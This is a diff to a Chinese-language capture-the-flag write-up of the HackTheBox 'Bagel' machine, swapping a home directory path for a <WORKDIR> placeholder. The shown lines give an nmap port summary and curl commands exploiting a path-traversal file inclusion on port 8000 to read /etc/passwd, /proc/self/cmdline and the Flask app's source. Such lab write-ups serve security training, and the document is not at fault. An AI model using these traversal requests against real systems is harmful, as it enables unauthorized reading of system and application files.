@@ -9,7 +9,7 @@ attack_chain:
   - nmap扫描: 22/5000/8000端口
   - 8000端口Werkzeug 2.2.2 + Python 3.10.9 Flask
   - LFI: curl 'http://bagel.htb:8000?page=../../../../../../etc/passwd'
-  - 读取/proc/self/cmdline获取app路径 /home/developer/app/app.py
+  - 读取/proc/self/cmdline获取app路径 <WORKDIR>/app/app.py
   - 下载 app.py 源码
   - Flask + websocket + json 解析器
   - 进一步利用
@@ -49,9 +49,9 @@ phil:x:1001:1001::/home/phil:/bin/bash
 ```bash
 $ curl 'http://bagel.htb:8000?page=../../../../../../proc/self/cmdline' --output cmdline
 $ cat cmdline
-python3/home/developer/app/app.py
+python3<WORKDIR>/app/app.py
 
-$ curl 'http://bagel.htb:8000?page=../../../../../../home/developer/app/app.py' --output app.py
+$ curl 'http://bagel.htb:8000?page=../../../../../..<WORKDIR>/app/app.py' --output app.py
 $ cat app.py
 from flask import Flask, request, send_file, redirect, Response
 import os.path
